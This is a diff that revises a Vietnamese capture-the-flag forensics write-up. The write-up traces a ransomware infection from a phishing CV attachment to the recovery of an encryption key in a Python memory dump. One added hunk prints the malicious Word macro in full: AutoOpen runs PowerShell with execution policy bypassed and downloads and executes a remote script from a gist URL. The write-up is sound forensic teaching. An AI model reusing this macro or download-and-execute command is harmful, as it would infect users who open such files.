@@ -1,6 +1,7 @@
 ## Recruitment
 Chúng ta có một file zip chứa file python dump và các tệp của người dùng.
-Có thể thấy rằng các tệp trong thư mục 'Importance' đã bị mã hóa với đuôi là '.enc,' cùng với một file note.txt.
+
+Có thể thấy rằng các tệp trong thư mục 'Importance' đã bị mã hóa với đuôi là '.enc', cùng với một file `note.txt`.
 
 ![](./assets/20261213184633.png)
 
@@ -8,23 +9,27 @@ Có thể thấy rằng các tệp trong thư mục 'Importance' đã bị mã h
 
 
 Từ đó, ta có thể kết luận rằng người dùng đã bị nhiễm mã độc mã hóa dữ liệu.
-Kiểm tra thư mục Desktop, ta thấy một tệp có vẻ là hồ sơ được gửi, với CV đính kèm ở cuối.
+
+Kiểm tra thư mục Desktop, ta thấy một tệp có vẻ là hồ sơ được gửi và ở cuối có đính kèm 1 file `CV.zip`
+
+![](./assets/20261214140144.png)
+
 
 ![](./assets/1.png)
 
 
 
-Đọc tệp đó ta tìm được mật khẩu để giải nén file ZIP và `Content-Transfer-Encoding: base64`
+Khi đọc tệp này ta tìm được mật khẩu để giải nén file ZIP và `Content-Transfer-Encoding: base64`
 
 `*PASSWORD for ZIP file: cbdbcdasiuwehuiewhfiuhecd*`
 
-Vì vậy ta chép dữ liệu vào một tệp, giải mã base64 rồi giải nén file ZIP
+Vì vậy ta chép dữ liệu của file CV vào một tệp, giải mã base64 rồi giải nén file ZIP
 
 ![](./assets/20261213191818.png)
 
 
 
-Ở đây ta thấy một file được gửi đi đó là CV.doc
+Ở đây ta thấy một file được gửi đi đó là `CV.doc`
 
 Có vẻ người dùng đã bị nhiễm mã độc sau khi nhấn “Enable Content” trong file CV.doc.
 
@@ -40,12 +45,26 @@ Từ đây ta tìm kiếm trên google về 'downloader.heur2/w97m'
 
 
 
-Đây là một loại mã độc trong macro của file DOC. Tìm hiểu thêm trên google, ta có thể dùng `oletools` toolkit để phân tích các loại file này.
+Đây là một loại mã độc được giấu trong macro của file DOC.
+Tìm hiểu thêm trên google, ta có thể dùng `oletools` toolkit để phân tích các loại file này.
 
+![](./assets/20261214141353.png)
 ![](./assets/20261213192913.png)
 
 
-Sử dụng lệnh `$ olevba CV.doc` thì ta thấy một đoạn code
+Khi sử dụng lệnh `$ olevba CV.doc` thì ta thấy một đoạn mã độc sau:
+
+```
+Sub AutoOpen()
+    Call x
+
+End Sub
+Sub x()
+    Dim a As Object
+    Set a = CreateObject("WScript.Shell")
+    a.Run "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command ""IEX(New-Object Net.WebClient).DownloadString('https://gist.github.com/erin2483921/2236f261401a73a2439f3686e4fb6687/raw')"
+End Sub
+```
 
 Mã độc này lấy code từ 'https://gist.githubusercontent.com/erin2483921/2236f261401a73a2439f3686e4fb6687/raw'
 
@@ -189,10 +208,12 @@ c_off+=e_size
 ```
 
   
-nghĩa là script lưu toàn bộ blob gồm f_bytes + KEY + marker vào vùng nhớ cấp phát bằng VirtualAlloc, và phần này sẽ nằm bên trong file python.exe.dump.
-để tìm KEY, nhận thấy rằng blob mà script viết vào khối dữ liệu sẽ gồm tên file + một số byte 00 và KEY và marker
+nghĩa là script lưu toàn bộ blob gồm f_bytes + KEY + marker vào vùng nhớ cấp phát bằng VirtualAlloc, và phần này sẽ nằm bên trong file `python.exe.dmp`.
+để tìm KEY, nhận thấy rằng blob mà script viết vào khối dữ liệu đó sẽ gồm tên file + một số byte 00 và KEY và marker
 
 mà marker là `'\xAA\xBB\xCC\xDD\xEE\xFF\x11\x22'`
+
+=> KEY cần tìm sẽ nằm trước phần marker này
 
 ta sẽ tìm marker trong file dump
 
